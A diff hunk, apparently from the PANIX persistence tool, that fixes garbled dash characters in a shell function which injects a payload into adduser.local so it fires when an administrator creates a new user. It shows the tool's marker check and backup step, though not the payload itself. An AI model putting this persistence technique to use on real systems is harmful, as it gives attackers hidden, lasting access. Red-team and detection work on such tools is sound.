@@ -10,7 +10,7 @@ setup_adduser_hook() {
 	# /usr/local/sbin/adduser.local is called by adduser(8) after
 	# successfully creating a new user account. This is a forward-looking
 	# persistence technique: the payload fires when an admin creates
-	# a new user ΓÇö a high-value operational event.
+	# a new user - a high-value operational event.
 	#
 	# The script receives: $1=username $2=uid $3=gid $4=home_directory
 	#
@@ -235,9 +235,9 @@ unset _ah_lf _ah_cd _ah_lt _ah_now _ah_run
 HOOK_BLOCK
 
 	if [[ -f "$hook_script" ]]; then
-		# File already exists ΓÇö check if already injected
+		# File already exists - check if already injected
 		if grep -q "PANIX_ADDUSER_START" "$hook_script" 2>/dev/null; then
-			echo "[!] Already injected into $hook_script ΓÇö skipping."
+			echo "[!] Already injected into $hook_script - skipping."
 		else
 			cp -p "$hook_script" "${hook_script}.panix.bak"
 			echo "[*] Backed up existing $hook_script"
